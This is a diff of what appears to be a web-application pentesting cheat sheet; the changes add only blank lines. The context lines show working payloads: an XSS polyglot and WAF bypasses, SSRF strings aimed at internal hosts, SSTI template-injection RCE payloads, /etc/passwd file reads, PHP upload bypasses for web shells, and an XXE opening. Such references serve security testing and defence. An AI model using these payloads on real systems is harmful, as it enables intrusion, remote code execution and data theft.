@@ -43,6 +43,7 @@ JS context:
 ```
 
 ### WAF Bypass
+
 ```
 Polyglot: jaVasCript:/*-/*`/*`/*'/*"/*/(/* */oNcliCk=alert() )
 HTML entities: &#x3C;script&#x3E;
@@ -101,6 +102,7 @@ JSON: Content-Type: application/json
 **Exploitation**: Internal network access, cloud metadata
 
 ### Payloads
+
 ```
 http://127.0.0.1
 http://[::1]
@@ -115,6 +117,7 @@ dict://127.0.0.1:6379/
 ```
 
 ### Bypass
+
 ```
 DNS rebinding
 URL encoding: %32%31%37%2e%30%2e%30%2e%31
@@ -131,6 +134,7 @@ Octal IP: http://0177.0.0.01/
 **Exploitation**: Unauthorized data access
 
 ### Techniques
+
 ```
 Sequential ID: /api/users/1 → /api/users/2
 GUID/UUID manipulation
@@ -147,6 +151,7 @@ GraphQL over-fetching: query { user(id: 2) { email password } }
 **Exploitation**: RCE via template engine
 
 ### Detection Payloads
+
 ```
 {{7*7}}     → 49 = Jinja2/Twig
 ${7*7}      → 49 = Freemarker/Velocity
@@ -156,6 +161,7 @@ ${{7*7}}    → 49 = AngularJS
 ```
 
 ### RCE Payloads
+
 ```
 Jinja2: {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 Freemarker: ${"freemarker.template.utility.Execute"?new()("id")}
@@ -185,6 +191,7 @@ file:///etc/passwd
 **Exploitation**: Web shell → RCE
 
 ### Bypass Techniques
+
 ```
 Extension: .php → .pHp, .php5, .phtml, .php.jpg, .php%00.jpg
 Content-Type: image/jpeg ← but contains PHP
@@ -200,6 +207,7 @@ Polyglot: valid image + PHP code
 **Exploitation**: File read, SSRF, DoS
 
 ### Payload
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [
